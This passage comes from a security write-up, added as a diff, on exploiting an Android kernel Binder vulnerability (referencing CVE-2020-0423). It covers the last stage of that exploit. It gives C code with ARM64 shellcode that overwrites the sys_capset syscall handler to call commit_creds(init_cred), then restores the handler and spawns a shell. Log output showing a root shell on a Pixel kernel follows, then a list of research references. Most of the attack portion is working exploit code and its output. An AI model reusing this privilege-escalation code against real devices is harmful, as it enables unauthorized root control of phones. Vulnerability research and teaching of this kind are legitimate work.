+[6397] exploit.c:508:trigger_thread_func(): After: enforcing = 0
+```
+
+##### Init Credentials
+
+The last remaining issue is to get root permissions for our process. To achieve this, we will use our read/write primitive to temporarily patch a syscall handler. In our case, we will patch `sys_capset`, but in practice any syscall could be used, just make sure to lower the chances that it gets called while the exploit is running.
+
+In order to get `root`'s permissions and capabilities, we will change our exploit process' credentials to `init`'s credentials. A simple `commit_creds` on [`init_cred`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/kernel/cred.c#44) will do the trick.
+
+A potential C implementation of this process could be as follows:
+
+```
+#define LO_DWORD(addr) ((addr) & 0xffffffff)
+#define HI_DWORD(addr) LO_DWORD((addr) >> 32)
+
+/* Preparing addresses for the shellcode */
+uint64_t sys_capset_addr = base + 0x80000 + SYS_CAPSET;
+uint64_t init_cred_addr = kaslr_leak + INIT_CRED;
+uint64_t commit_creds_addr = kaslr_leak + COMMIT_CREDS;
+
+uint32_t shellcode[] = {
+    // commit_creds(init_cred)
+    0x58000040, // ldr x0, .+8
+    0x14000003, // b   .+12
+    LO_DWORD(init_cred_addr),
+    HI_DWORD(init_cred_addr),
+    0x58000041, // ldr x1, .+8
+    0x14000003, // b   .+12
+    LO_DWORD(commit_creds_addr),
+    HI_DWORD(commit_creds_addr),
+    0xA9BF7BFD, // stp x29, x30, [sp, #-0x10]!
+    0xD63F0020, // blr x1
+    0xA8C17BFD, // ldp x29, x30, [sp], #0x10
+
+    0x2A1F03E0, // mov w0, wzr
+    0xD65F03C0, // ret
+};
+
+/* Saving sys_capset current code */
+uint8_t sys_capset[sizeof(shellcode)];
+memcpy(sys_capset, sys_capset_addr, sizeof(sys_capset));
+
+/* Patching sys_capset with our shellcode */
+debug_print("Patching SyS_capset()\n");
+memcpy(sys_capset_addr, shellcode, sizeof(shellcode));
+
+/* Calling our patched version of sys_capset */
+ret = capset(NULL, NULL);
+debug_printf("capset returned %d", ret);
+if (ret < 0) perror("capset failed");
+
+/* Restoring sys_capset */
+debug_print("Restoring SyS_capset()");
+memcpy(sys_capset_addr, sys_capset, sizeof(sys_capset));
+
+/* Starting a shell */
+system("sh");
+
+exit(0);
+```
+
+##### Root Shell
+
+Finally, we can put everything together and start the exploit to obtain a root shell.
+
+```
+[6397] exploit.c:508:trigger_thread_func(): Patching SyS_capset()
+[6397] exploit.c:585:trigger_thread_func(): capset returned 0
+[6397] exploit.c:588:trigger_thread_func(): Restoring SyS_capset()
+id
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+uname -a
+Linux localhost 4.14.170-g5513138224ab-ab6570431 #1 SMP PREEMPT Tue Jun 9 02:18:01 UTC 2020 aarch64
+```
+
+## References
+
+- *Binder Transactions In The Bowels of the Linux Kernel* - Synkactiv
+  - <https://www.synacktiv.com/en/publications/binder-transactions-in-the-bowels-of-the-linux-kernel>
+- *Exploiting CVE-2020-0041: Escaping the Chrome Sandbox* - Blue Frost Security
+  - Part 1: <https://labs.bluefrostsecurity.de/blog/2020/03/31/cve-2020-0041-part-1-sandbox-escape/>
+  - Part 2: <https://labs.bluefrostsecurity.de/blog/2020/04/08/cve-2020-0041-part-2-escalating-to-root/>
+- *Android Kernel Sources* - Before the patch for CVE-2020-0423
+  - <https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/>
+- *Service Manager Sources*
+  - <https://android.googlesource.com/platform/frameworks/native/+/5516d77f61c0553f20b7332842863bc511a97074/cmds/servicemanager/binder.c>
+- *Building a Pixel kernel with KASAN+KCOV*
+  - <https://source.android.com/devices/tech/debug/kasan-kcov>
+- *The SLUB allocator* - PaoloMonti42
+  - <https://github.com/PaoloMonti42/salt/blob/master/docs/0x00_SLUB_refresher.md>
+- *Google Developers* - Pixel 4 "flame" factory images
+  - <https://developers.google.com/android/images#flame>
+- *Mitigations are attack surface, too* - Project Zero
+  - <https://googleprojectzero.blogspot.com/2020/02/mitigations-are-attack-surface-too.html>
+- *CVE-2017-11176: A step-by-step Linux Kernel exploitation* - Lexfo
+  - Part 1: <https://blog.lexfo.fr/cve-2017-11176-linux-kernel-exploitation-part1.html>
+  - Part 2: <https://blog.lexfo.fr/cve-2017-11176-linux-kernel-exploitation-part2.html>
+  - Part 3: <https://blog.lexfo.fr/cve-2017-11176-linux-kernel-exploitation-part3.html>
+  - Part 4: <https://blog.lexfo.fr/cve-2017-11176-linux-kernel-exploitation-part4.html>
+- *KSMA: Breaking Android kernel isolation and Rooting with ARM MMU features* - ThomasKing
+  - <https://i.blackhat.com/briefings/asia/2018/asia-18-WANG-KSMA-Breaking-Android-kernel-isolation-and-Rooting-with-ARM-MMU-features.pdf>
+
+© 2020 Longterm Security, Inc.
